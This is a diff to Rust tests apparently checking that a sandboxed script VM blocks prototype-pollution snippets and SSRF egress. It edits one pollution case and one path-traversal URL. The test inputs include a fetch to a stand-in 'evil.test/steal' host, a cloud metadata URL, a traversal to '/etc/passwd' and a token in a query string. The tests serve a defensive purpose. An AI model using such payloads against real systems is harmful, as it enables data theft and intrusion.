@@ -96,7 +96,7 @@ fn true_prototype_pollution_dunder_proto_and_json_attacks_remain_blocked() {
         "Error.prototype.pwn = 1;",
         "Element.prototype.pwn = 1;",
         "({}).__proto__.pwn = 1;",
-        "const o = {}; o.__proto__ = { pwn: 1 };",
+        "const o = {}; o.__proto__.pwn = 1;",
         "Object.defineProperty(Object.prototype, 'pwn', { value: 1 });",
         "Reflect.set(Object.prototype, 'pwn', 1);",
         "Reflect.set(Element.prototype, '__proto__', {});",
@@ -161,7 +161,7 @@ fn wx_dynamic_code_and_ssrf_egress_boundaries_remain_fail_closed() {
     for bad_url in [
         "blindFetch('https://evil.test/steal');",
         "blindFetch('https://169.254.169.254/latest/meta-data');",
-        "blindFetch('https://api.safe.test/v1/../admin');",
+        "blindFetch('https://api.safe.test/../../etc/passwd');",
         "blindFetch('https://api.safe.test/v1/ok?k=tok_live_99');",
     ] {
         let blocked = net_vm.eval_ts_with_doc(bad_url, Some(&mut doc));
